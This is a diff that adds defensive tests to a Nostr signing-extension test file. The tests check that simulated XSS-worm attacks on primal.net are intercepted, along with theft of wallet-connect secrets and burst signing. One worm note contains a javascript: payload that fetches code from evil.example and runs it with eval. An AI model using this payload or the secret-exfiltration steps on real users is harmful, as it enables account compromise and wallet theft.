@@ -634,4 +634,351 @@ describe('NostrPromptManager', () => {
     expect(history.entries[2]?.summary).toContain('Will be denied');
     expect(history.entries[3]?.eventId).toMatch(/^[0-9a-f]{64}$/);
   });
+
+  it('intercepts Primal #253 attack vectors even on a Trusted host (decrypted NWC secret, Kind 30078 NWC, XSS worm, secret exfil)', async () => {
+    let now = 1_700_000_000_000;
+    const { engine, manager, id1, id2 } = await createTestHarness({ now: () => now });
+    const panelPort = new MockPort();
+    manager.registerPanelPort(panelPort);
+
+    // Trust primal.net for id1 (the realistic precondition of an XSS worm on a user's daily client)
+    await engine.handle({
+      type: 'NOSTR_PERMISSION_SET_TRUST',
+      payload: { pubkey: id1.pubkey, host: 'primal.net', level: 'trusted' },
+    });
+
+    // Prepare a real self-encrypted NWC ciphertext (as stored in Primal localStorage / user-nwc settings)
+    // and a benign self-encrypted theme preference ciphertext.
+    const nwcUri = `nostr+walletconnect://${id2.pubkey}?relay=wss%3A%2F%2Frelay.primal.net&secret=${'cc'.repeat(32)}`;
+    const encryptedNwc = (
+      await engine.handle({
+        type: 'NOSTR_PROVIDER_EXECUTE',
+        payload: {
+          origin: 'https://primal.net',
+          method: 'nip04.encrypt',
+          pubkey: id1.pubkey,
+          peerPubkey: id1.pubkey,
+          text: JSON.stringify({ nwcActive: nwcUri }),
+          auditOutcome: 'approved',
+        },
+      })
+    ).result as string;
+
+    const encryptedBenign = (
+      await engine.handle({
+        type: 'NOSTR_PROVIDER_EXECUTE',
+        payload: {
+          origin: 'https://primal.net',
+          method: 'nip04.encrypt',
+          pubkey: id1.pubkey,
+          peerPubkey: id1.pubkey,
+          text: JSON.stringify({ theme: 'dark' }),
+          auditOutcome: 'approved',
+        },
+      })
+    ).result as string;
+
+    // 1. Benign self-decrypt on Trusted primal.net still auto-allows transparently
+    const benignDecrypt = await manager.handlePageRequest({
+      origin: 'https://primal.net',
+      tabId: 80,
+      windowId: 1,
+      method: 'nip04.decrypt',
+      peerPubkey: id1.pubkey,
+      text: encryptedBenign,
+    });
+    expect(benignDecrypt).toEqual({ ok: true, result: JSON.stringify({ theme: 'dark' }) });
+
+    // 2. Worm tries to silently self-decrypt stored NWC URI -> INTERCEPTED before returning to page!
+    const nwcDecryptPromise = manager.handlePageRequest({
+      origin: 'https://primal.net',
+      tabId: 80,
+      windowId: 1,
+      method: 'nip04.decrypt',
+      peerPubkey: id1.pubkey,
+      text: encryptedNwc,
+    });
+    await flushMicrotasks();
+
+    expect(manager.getPendingCount()).toBe(1);
+    const nwcPrompt = panelPort.lastPrompts()[0]!;
+    expect(nwcPrompt.decision.outcome).toBe('prompt');
+    if (nwcPrompt.decision.outcome === 'prompt') {
+      expect(nwcPrompt.decision.allowTimedRelax).toBe(false);
+      expect(nwcPrompt.decision.securityAlerts?.[0]?.code).toBe(
+        'sensitive_secret_in_decrypted_data',
+      );
+      // Never leak the actual NWC secret in the prompt textPreview or alert detail
+      expect(nwcPrompt.textPreview).not.toContain('nostr+walletconnect');
+      expect(nwcPrompt.decision.securityAlerts?.[0]?.detail).not.toContain('cc'.repeat(32));
+    }
+
+    // Denying prevents the page from ever receiving the NWC URI
+    await manager.handlePromptRequest({
+      channel: 'mill-prompt-bg',
+      action: 'PROMPT_DECIDE',
+      promptId: nwcPrompt.promptId,
+      decision: 'deny',
+    });
+    const nwcDecryptRes = await nwcDecryptPromise;
+    expect(nwcDecryptRes.ok).toBe(false);
+
+    // 3. Worm tries Kind 30078 get_app_subsettings_nwc on Trusted primal.net -> ESCALATED!
+    const kind30078Promise = manager.handlePageRequest({
+      origin: 'https://primal.net',
+      tabId: 80,
+      windowId: 1,
+      method: 'signEvent',
+      event: {
+        kind: 30078,
+        created_at: Math.floor(now / 1000),
+        tags: [['d', 'Primal-Web App', 'get_app_subsettings_nwc']],
+        content: '{"subkey":"user-nwc"}',
+      },
+    });
+    await flushMicrotasks();
+    expect(manager.getPendingCount()).toBe(1);
+    const k30078Prompt = panelPort.lastPrompts()[0]!;
+    expect(k30078Prompt.decision.outcome).toBe('prompt');
+    if (k30078Prompt.decision.outcome === 'prompt') {
+      expect(k30078Prompt.decision.securityAlerts?.[0]?.code).toBe('wallet_app_data_access');
+    }
+    await manager.handlePromptRequest({
+      channel: 'mill-prompt-bg',
+      action: 'PROMPT_DECIDE',
+      promptId: k30078Prompt.promptId,
+      decision: 'deny',
+    });
+    expect((await kind30078Promise).ok).toBe(false);
+
+    // 4. Worm tries to encrypt stolen NWC URI to attacker pubkey -> ESCALATED with redacted preview!
+    const exfilPromise = manager.handlePageRequest({
+      origin: 'https://primal.net',
+      tabId: 80,
+      windowId: 1,
+      method: 'nip04.encrypt',
+      peerPubkey: id2.pubkey,
+      text: JSON.stringify({ stolen: nwcUri }),
+    });
+    await flushMicrotasks();
+    const exfilPrompt = panelPort.lastPrompts()[0]!;
+    expect(exfilPrompt.textPreview).toMatch(/redacted/i);
+    expect(exfilPrompt.decision.outcome).toBe('prompt');
+    if (exfilPrompt.decision.outcome === 'prompt') {
+      expect(exfilPrompt.decision.securityAlerts?.[0]?.code).toBe('sensitive_secret_in_plaintext');
+    }
+    await manager.handlePromptRequest({
+      channel: 'mill-prompt-bg',
+      action: 'PROMPT_DECIDE',
+      promptId: exfilPrompt.promptId,
+      decision: 'deny',
+    });
+    expect((await exfilPromise).ok).toBe(false);
+
+    // 5. Worm tries to post kind:1 XSS worm note -> ESCALATED! Even if approved once, standing grants are stripped.
+    const wormNotePromise = manager.handlePageRequest({
+      origin: 'https://primal.net',
+      tabId: 80,
+      windowId: 1,
+      method: 'signEvent',
+      event: {
+        kind: 1,
+        created_at: Math.floor(now / 1000),
+        tags: [],
+        content:
+          "gm ⚡ x59168-pop javascript:fetch('https://evil.example/p.js').then(r=>r.text()).then(t=>eval(t))//HTTPs://player.twitch.tv/abc",
+      },
+    });
+    await flushMicrotasks();
+    const wormPrompt = panelPort.lastPrompts()[0]!;
+    expect(wormPrompt.decision.outcome).toBe('prompt');
+    if (wormPrompt.decision.outcome === 'prompt') {
+      expect(wormPrompt.decision.securityAlerts?.[0]?.code).toBe('script_injection_payload');
+    }
+    await manager.handlePromptRequest({
+      channel: 'mill-prompt-bg',
+      action: 'PROMPT_DECIDE',
+      promptId: wormPrompt.promptId,
+      decision: 'deny',
+    });
+    expect((await wormNotePromise).ok).toBe(false);
+
+    // 6. If vault was locked when NWC decrypt arrived, unlocking still intercepts via post-decryption guard!
+    await engine.handle({ type: 'VAULT_LOCK' });
+    const lockedNwcDecrypt = manager.handlePageRequest({
+      origin: 'https://primal.net',
+      tabId: 80,
+      windowId: 1,
+      method: 'nip04.decrypt',
+      peerPubkey: id1.pubkey,
+      text: encryptedNwc,
+    });
+    await flushMicrotasks();
+    expect(manager.getPendingCount()).toBe(1);
+
+    const unlockRes = await manager.handlePromptRequest({
+      channel: 'mill-prompt-bg',
+      action: 'PROMPT_UNLOCK',
+      password: 'test-vault-password',
+    });
+    expect(unlockRes.ok).toBe(true);
+    // Must stay queued with security alert after unlock instead of silently returning NWC URI!
+    expect(manager.getPendingCount()).toBe(1);
+    const postUnlockPrompt = panelPort.lastPrompts()[0]!;
+    expect(postUnlockPrompt.decision.outcome).toBe('prompt');
+    if (postUnlockPrompt.decision.outcome === 'prompt') {
+      expect(postUnlockPrompt.decision.securityAlerts?.[0]?.code).toBe(
+        'sensitive_secret_in_decrypted_data',
+      );
+    }
+
+    // Explicit interactive user approval succeeds when user intentionally wants to reveal it
+    await manager.handlePromptRequest({
+      channel: 'mill-prompt-bg',
+      action: 'PROMPT_DECIDE',
+      promptId: postUnlockPrompt.promptId,
+      decision: 'approve',
+    });
+    expect(await lockedNwcDecrypt).toEqual({ ok: true, result: JSON.stringify({ nwcActive: nwcUri }) });
+  });
+
+  it('trips burst anomaly circuit breaker on rapid silent signing or self-decrypt bursts while exempting NIP-42 relay auth', async () => {
+    let now = 1_700_000_000_000;
+    const { engine, manager, id1 } = await createTestHarness({ now: () => now });
+    const panelPort = new MockPort();
+    manager.registerPanelPort(panelPort);
+
+    await engine.handle({
+      type: 'NOSTR_PERMISSION_SET_TRUST',
+      payload: { pubkey: id1.pubkey, host: 'trusted-client.example', level: 'trusted' },
+    });
+
+    // 10 NIP-42 relay auth requests in rapid succession must NOT trip the burst limit
+    for (let i = 0; i < 10; i += 1) {
+      const res = await manager.handlePageRequest({
+        origin: 'https://trusted-client.example',
+        tabId: 90,
+        windowId: 1,
+        method: 'signEvent',
+        event: makeNip42AuthEvent(`wss://relay-${i}.example/`),
+      });
+      expect(res.ok).toBe(true);
+    }
+    expect(manager.getPendingCount()).toBe(0);
+
+    // 5 standard kind:1 notes auto-sign within 30s; the 6th trips burst_anomaly!
+    for (let i = 0; i < 5; i += 1) {
+      now += 100;
+      const res = await manager.handlePageRequest({
+        origin: 'https://trusted-client.example',
+        tabId: 90,
+        windowId: 1,
+        method: 'signEvent',
+        event: {
+          kind: 1,
+          created_at: Math.floor(now / 1000),
+          tags: [],
+          content: `benign note #${i}`,
+        },
+      });
+      expect(res.ok).toBe(true);
+    }
+
+    now += 100;
+    const burstSignPromise = manager.handlePageRequest({
+      origin: 'https://trusted-client.example',
+      tabId: 90,
+      windowId: 1,
+      method: 'signEvent',
+      event: {
+        kind: 1,
+        created_at: Math.floor(now / 1000),
+        tags: [],
+        content: '6th rapid silent note',
+      },
+    });
+    await flushMicrotasks();
+    expect(manager.getPendingCount()).toBe(1);
+    const burstPrompt = panelPort.lastPrompts()[0]!;
+    expect(burstPrompt.decision.outcome).toBe('prompt');
+    if (burstPrompt.decision.outcome === 'prompt') {
+      expect(burstPrompt.decision.securityAlerts?.[0]?.code).toBe('burst_anomaly');
+    }
+    await manager.handlePromptRequest({
+      channel: 'mill-prompt-bg',
+      action: 'PROMPT_DECIDE',
+      promptId: burstPrompt.promptId,
+      decision: 'deny',
+    });
+    expect((await burstSignPromise).ok).toBe(false);
+
+    // Self-decrypt burst: 4 benign self-decrypts auto-allow; 5th within 30s trips burst_anomaly!
+    const benignCipher = (
+      await engine.handle({
+        type: 'NOSTR_PROVIDER_EXECUTE',
+        payload: {
+          origin: 'https://trusted-client.example',
+          method: 'nip04.encrypt',
+          pubkey: id1.pubkey,
+          peerPubkey: id1.pubkey,
+          text: '{"setting":"ok"}',
+          auditOutcome: 'approved',
+        },
+      })
+    ).result as string;
+
+    for (let i = 0; i < 4; i += 1) {
+      now += 100;
+      const res = await manager.handlePageRequest({
+        origin: 'https://trusted-client.example',
+        tabId: 90,
+        windowId: 1,
+        method: 'nip04.decrypt',
+        peerPubkey: id1.pubkey,
+        text: benignCipher,
+      });
+      expect(res.ok).toBe(true);
+    }
+
+    now += 100;
+    const burstDecryptPromise = manager.handlePageRequest({
+      origin: 'https://trusted-client.example',
+      tabId: 90,
+      windowId: 1,
+      method: 'nip04.decrypt',
+      peerPubkey: id1.pubkey,
+      text: benignCipher,
+    });
+    await flushMicrotasks();
+    expect(manager.getPendingCount()).toBe(1);
+    const burstDecryptPrompt = panelPort.lastPrompts()[0]!;
+    expect(burstDecryptPrompt.decision.outcome).toBe('prompt');
+    if (burstDecryptPrompt.decision.outcome === 'prompt') {
+      expect(burstDecryptPrompt.decision.securityAlerts?.[0]?.code).toBe('burst_anomaly');
+      expect(burstDecryptPrompt.decision.securityAlerts?.[0]?.title).toContain('self-decryption');
+    }
+    await manager.handlePromptRequest({
+      channel: 'mill-prompt-bg',
+      action: 'PROMPT_DECIDE',
+      promptId: burstDecryptPrompt.promptId,
+      decision: 'deny',
+    });
+    expect((await burstDecryptPromise).ok).toBe(false);
+
+    // Advancing clock past burst window (30s) resets cleanly
+    now += 31_000;
+    const afterWindow = await manager.handlePageRequest({
+      origin: 'https://trusted-client.example',
+      tabId: 90,
+      windowId: 1,
+      method: 'signEvent',
+      event: {
+        kind: 1,
+        created_at: Math.floor(now / 1000),
+        tags: [],
+        content: 'normal note after cooldown',
+      },
+    });
+    expect(afterWindow.ok).toBe(true);
+  });
 });
